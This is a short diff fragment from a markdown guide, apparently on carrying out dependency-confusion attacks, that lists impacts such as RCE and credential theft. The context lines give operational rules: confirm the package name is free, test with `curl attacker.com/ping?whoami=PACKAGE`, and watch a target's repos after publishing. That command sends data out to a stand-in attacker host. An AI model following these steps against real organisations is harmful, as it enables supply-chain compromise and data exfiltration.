@@ -219,6 +219,8 @@ impact: RCE | credential-theft | backdoor | dependency-confusion
 ```
 
 ## Rules
+
+
 - Always check if the package name is actually available before reporting
 - Test with a harmless payload first (e.g., `curl attacker.com/ping?whoami=PACKAGE`)
 - Monitor target's public repos for new package references after publishing
